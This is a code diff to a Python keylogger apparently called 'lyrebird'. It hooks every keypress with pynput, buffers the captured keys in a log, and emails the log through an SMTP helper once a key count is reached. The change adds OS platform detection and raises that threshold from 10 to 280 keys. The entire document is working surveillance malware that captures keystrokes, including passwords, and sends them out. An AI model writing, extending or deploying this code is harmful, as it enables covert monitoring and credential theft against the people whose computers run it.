@@ -1,10 +1,15 @@
+import io
+import logging
+from util.os_platform import os_platform_checker
 from pynput.keyboard import Key, Listener 
 from util.smtp_mail import send_email
-import logging
 from util.logger_util import get_logger
-import io
 
-#Setting up the Logger
+# OS platform checker 
+os_platform = os_platform_checker()
+
+
+# Setting up the Logger and IO Buffer
 logger = get_logger('lyrebird', level=logging.DEBUG)
 log_buffer = io.StringIO()
 handler = logging.StreamHandler(log_buffer)
@@ -24,7 +29,7 @@ logger.addHandler(handler)
 keys = ''
 count = 0
 # On Press function - This function runns everytime a key is pressed
-logger.info('START')
+logger.info("START: " + os_platform)
 def on_press(key):
 
 
@@ -36,9 +41,9 @@ def on_press(key):
     logger.info(keys)
 
     print(f"COUNT: {count}")
-    if count > 10:
+    if count > 280:
         logger.info('Sent by email')
-        logger.info('DONE')
+        logger.info("DONE" + os_platform)
         log_content = log_buffer.getvalue()
         send_email(log_content)
         keys=''
